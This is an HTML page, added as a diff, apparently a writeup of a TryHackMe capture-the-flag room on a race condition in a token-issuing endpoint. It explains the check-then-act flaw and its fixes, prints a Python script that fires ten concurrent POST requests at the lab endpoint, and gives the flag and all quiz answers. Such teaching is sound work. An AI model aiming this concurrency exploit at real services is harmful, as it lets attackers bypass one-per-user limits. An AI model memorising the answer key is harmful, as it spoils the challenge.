@@ -1,0 +1,330 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Last Cookie Standing — THM AoC 2026 Day 12 Writeup</title>
+<meta name="description" content="Help McSkidy find a race condition causing duplicate investigation tokens.">
+<meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
+<link rel="shortcut icon" href="../res/web_icon.png">
+<script>
+(function(){ try{ var t=localStorage.getItem('rc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
+</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:ital,wdth,wght@0,62..125,100..900&family=Geist+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../CSS/rc-design.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to writeup</a>
+
+<header class="hdr" role="banner">
+  <div class="hdr-in">
+    <div class="hdr-left">
+      <a class="brand-cell" href="../index.html" aria-label="Remote Coders Home">
+        <svg viewBox="0 0 34 24" height="22" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5l8 7-8 7"/><line x1="17" y1="19" x2="29" y2="19"/></svg>
+        <span class="hud">Remote Coders</span>
+      </a>
+      <nav class="mainnav" aria-label="Primary">
+        <ul>
+          <li><a class="navlink" href="../index.html"><span>Home</span></a></li>
+          <li><a class="navlink" href="../aoc2026.html"><span>AoC 2026</span></a></li>
+          <li><a class="navlink" href="../CTFs.html"><span>CTFs</span></a></li>
+          <li><a class="navlink" href="#theory"><span>Race Conditions</span></a></li>
+          <li><a class="navlink" href="#walkthrough"><span>Exploit</span></a></li>
+          <li class="sep"><a class="navlink active" href="#answers"><span>Flag &amp; Answers</span></a></li>
+        </ul>
+      </nav>
+    </div>
+    <div class="hdr-right">
+      <div class="right-cluster">
+        <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/raceconditions-aoc2026-k7m4qz9x2p" target="_blank" rel="noopener">Open THM Room ↗</a>
+      </div>
+      <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
+      <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false" aria-controls="mmenu">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="mmenu" id="mmenu" hidden>
+  <nav aria-label="Mobile">
+    <a class="mlink" href="../index.html">Home</a>
+    <a class="mlink" href="../aoc2026.html">AoC 2026 Hub</a>
+    <a class="mlink" href="../CTFs.html">CTFs</a>
+    <a class="mlink" href="#theory">Race Conditions</a>
+    <a class="mlink" href="#walkthrough">Exploit</a>
+    <a class="mlink" href="#answers"><span class="chip">Flag &amp; Answers</span></a>
+  </nav>
+  <div class="mmenu-spacer"></div>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/raceconditions-aoc2026-k7m4qz9x2p" target="_blank" rel="noopener">Open THM Room ↗</a>
+</div>
+
+<main id="main">
+  <!-- 01 HERO -->
+  <section id="top">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Race Conditions &amp; Concurrency</p>
+          <p class="hud faint rhs">TryHackMe AoC 2026 · Day 12 Writeup · Difficulty: Easy</p>
+        </div>
+      </div>
+
+      <div class="hero-center">
+        <div class="hero-banner" aria-hidden="true">
+          <img src="https://cdn-images.tryhackme.com/room-icons/66a0fc10eedec6c761912ac0-1795194504216" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
+        </div>
+        <div class="app-badge" data-reveal>
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/5f5ed9259575d24307292950-1795454622453" alt="TryHackMe AoC 2026 Day 12 Last Cookie Standing Room Icon" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <div class="app-name-row">
+            <span class="num-pill">12</span>
+            <span class="app-wordmark">LastCookie<span>Standing</span></span>
+            <span class="diff-badge diff-easy"><span class="diff-bars" aria-hidden="true"><i></i><i></i><i></i></span>Easy</span>
+          </div>
+        </div>
+
+        <h1 data-reveal>Last Cookie <span class="app-hl">Standing</span>.</h1>
+        <p class="hero-sub" data-reveal>
+          Help McSkidy find a race condition causing duplicate investigation tokens.
+        </p>
+
+        <div class="hero-actions" data-reveal>
+          <div class="btnrow">
+            <a class="btn btn-primary" href="#walkthrough">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
+              Read Walkthrough
+            </a>
+            <button class="btn btn-outline" type="button" data-copy-val="THM{one_token_too_many}">Copy Flag</button>
+            <a class="btn btn-outline" href="https://tryhackme.com/room/raceconditions-aoc2026-k7m4qz9x2p" target="_blank" rel="noopener">TryHackMe Room ↗</a>
+          </div>
+          <p class="hud faint">Difficulty: Easy &middot; Task 1–2 &middot; Race Condition &middot; Concurrent POST &middot; Flag Captured</p>
+        </div>
+      </div>
+
+      <!-- Showcase Frame -->
+      <figure class="showcase">
+        <div class="showcase-bar">
+          <figcaption class="hud faint">Wareville Incident Review Portal · Race Condition</figcaption>
+          <p class="hud faint">AoC 2026 · Day 12</p>
+        </div>
+        <div class="showcase-stage">
+          <span aria-hidden="true" class="tick tick-in-tl"></span>
+          <span aria-hidden="true" class="tick tick-in-tr"></span>
+          <span aria-hidden="true" class="tick tick-in-bl"></span>
+          <span aria-hidden="true" class="tick tick-in-br"></span>
+          <div class="pipeline-box" style="max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px">
+            <p class="hud app-hl">Three Steps · Concurrent Check-Then-Act Flaw</p>
+            <div class="grid-3" style="margin-top:18px;border:1px solid var(--line)">
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">01 · Endpoint</p>
+                <h3 style="margin-top:8px;font-size:22px">POST /issue-token</h3>
+                <p style="font-size:13px">Sequential clicks on <code>/api/reports/12/issue-token</code> allow only <strong>one</strong> token per report.</p>
+              </div>
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">02 · Timing Window</p>
+                <h3 style="margin-top:8px;font-size:22px">10 Concurrent Threads</h3>
+                <p style="font-size:13px">Python <code>ThreadPoolExecutor</code> sends 10 simultaneous <code>POST</code> requests before state updates.</p>
+              </div>
+              <div class="gcard" style="padding:20px">
+                <p class="hud faint">03 · Result &amp; Fix</p>
+                <h3 style="margin-top:8px;font-size:22px">Atomic Locking</h3>
+                <p style="font-size:13px">Multiple tokens issue, revealing <code>THM{one_token_too_many}</code>. Fix with DB locks &amp; unique constraints.</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </figure>
+    </div>
+  </section>
+
+  <!-- 02 THEORY -->
+  <section id="theory">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Task 2 · Race Conditions</p>
+          <p class="hud faint rhs">Timing &amp; State Updates</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Safe sequentially, broken <span class="app-hl">concurrently</span>.</h2>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Root Cause</span><span class="hud faint">Check-Then-Act</span></div>
+          <h3>Why Timing Breaks the Rule</h3>
+          <p>
+            The backend checks if report 12 has a token, generates a token, and then marks the report as processed. Because those steps are not atomic, concurrent requests pass the initial check before the state updates—not an AI classifier bug (<code class="inline-code">nay</code>), but a backend <strong>timing</strong> flaw.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Remediation</span><span class="hud faint">Backend Enforcement</span></div>
+          <h3>How to Fix Race Conditions</h3>
+          <p>
+            Enforce the one-token-per-report rule even under concurrent load using <strong>atomic operations</strong>, <strong>database locking</strong>, <strong>transactions with uniqueness constraints</strong>, and <strong>idempotency controls</strong>.
+          </p>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <!-- 03 WALKTHROUGH -->
+  <section id="walkthrough">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Exploiting /api/reports/12/issue-token</p>
+          <p class="hud faint rhs">Python Concurrent Script</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Sending ten <span class="app-hl">POST</span> requests at once.</h2>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud faint">Python · Concurrent Race Condition Test</span>
+          <button class="copy-btn" type="button" data-copy-val="python3 -c 'import concurrent.futures, requests; r = list(concurrent.futures.ThreadPoolExecutor(10).map(lambda _: requests.post(&quot;http://MACHINE_IP/api/reports/12/issue-token&quot;).json(), range(10))); print(&quot;\n&quot;.join(map(str, r)))'">Copy One-Liner</button>
+        </div>
+        <pre><span class="cmt"># Reset Lab in the portal first, then fire 10 concurrent POST requests</span>
+import concurrent.futures
+import requests
+
+URL = "http://MACHINE_IP/api/reports/12/issue-token"
+
+def issue_token():
+    return requests.post(URL).json()
+
+with concurrent.futures.ThreadPoolExecutor(max_workers=10) as executor:
+    results = list(executor.map(lambda _: issue_token(), range(10)))
+
+for result in results:
+    print(result)
+<span class="cmt"># Refreshing the portal shows duplicate tokens &amp; flag: THM{one_token_too_many}</span></pre>
+      </div>
+    </div>
+  </section>
+
+  <!-- 04 ANSWERS & FLAG -->
+  <section id="answers">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Answers &amp; Flag</p>
+          <p class="hud faint rhs">Verified · Day 12 Complete</p>
+        </div>
+      </div>
+
+      <div class="split-cta">
+        <div class="split-panel">
+          <p class="hud app-hl">Room Complete · 6 / 6 Questions Solved · Easy</p>
+          <h3>One token <span class="app-hl">too many</span>.</h3>
+          <p>
+            Firing ten concurrent <code>POST</code> requests at <code>/api/reports/12/issue-token</code> raced past the backend validation check and issued duplicate investigation tokens for the same report.
+          </p>
+          <ul class="check-row hud">
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Race Condition</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Concurrent POST</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Flag Captured</li>
+          </ul>
+        </div>
+        <div class="flag-box">
+          <p class="hud">Recovered Flag · Task 2</p>
+          <code class="flag-val">THM{one_token_too_many}</code>
+          <button class="btn" type="button" data-copy-val="THM{one_token_too_many}">Copy Flag</button>
+        </div>
+      </div>
+
+      <div class="answers-grid">
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 01</p>
+            <p class="acard-q">What type of vulnerability can happen when multiple requests interact with the same resource at nearly the same time?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">race condition</span>
+            <button class="copy-btn" type="button" data-copy-val="race condition">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 02</p>
+            <p class="acard-q">What makes a race condition possible when several requests reach the same resource before the backend updates its state?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">timing</span>
+            <button class="copy-btn" type="button" data-copy-val="timing">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 03</p>
+            <p class="acard-q">How many investigation tokens should one report generate?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">one</span>
+            <button class="copy-btn" type="button" data-copy-val="one">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 04</p>
+            <p class="acard-q">What HTTP method is used to issue the token?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">POST</span>
+            <button class="copy-btn" type="button" data-copy-val="POST">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 05</p>
+            <p class="acard-q">Is the AI classifier the root cause of this vulnerability (yea/nay)?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">nay</span>
+            <button class="copy-btn" type="button" data-copy-val="nay">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Task 2 · Question 06</p>
+            <p class="acard-q">What flag is revealed after you generate multiple investigation tokens for the same report?</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">THM{one_token_too_many}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{one_token_too_many}">Copy</button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="frame">
+    <div class="fbottom">
+      <p class="hud faint">TryHackMe Advent of Cyber 2026 — Day 12 Writeup</p>
+      <p class="hud faint"><a href="../aoc2026.html">&larr; AoC 2026 Hub</a> · <a href="../tryhackme.html">THM Walkthroughs</a></p>
+    </div>
+  </div>
+</footer>
+
+<script defer src="../js/rc-ui.js"></script>
+</body>
+</html>
